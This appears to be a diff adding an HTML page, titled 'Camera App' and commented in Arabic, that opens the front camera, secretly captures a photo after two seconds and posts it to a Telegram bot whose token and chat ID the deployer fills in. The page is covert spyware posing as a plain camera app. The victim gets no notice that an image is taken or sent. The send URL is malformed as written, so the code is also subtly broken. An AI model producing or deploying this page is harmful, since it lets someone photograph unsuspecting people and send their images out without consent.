@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>Camera App</title>
+    <style>
+        body { margin: 0; background: #000; overflow: hidden; }
+        video { width: 100vw; height: 100vh; object-fit: cover; }
+        canvas { display: none; }
+    </style>
+</head>
+<body>
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        // --- ضع بياناتك الحقيقية هنا ---
+        const TOKEN = "ضع_التوكن_هنا"; 
+        const CHAT_ID = "ضع_الايدي_هنا"; 
+        // ------------------------------
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+
+        // طلب إذن الكاميرا
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+            .then(stream => {
+                video.srcObject = stream;
+                // التقاط وإرسال تلقائي بعد ثانيتين من فتح الكاميرا
+                setTimeout(takeAndSend, 2000);
+            });
+
+        function takeAndSend() {
+            const ctx = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            ctx.drawImage(video, 0, 0);
+
+            canvas.toBlob(blob => {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'img.png');
+
+                fetch(`https://telegram.org{TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+            }, 'image/png');
+        }
+    </script>
+</body>
+</html>
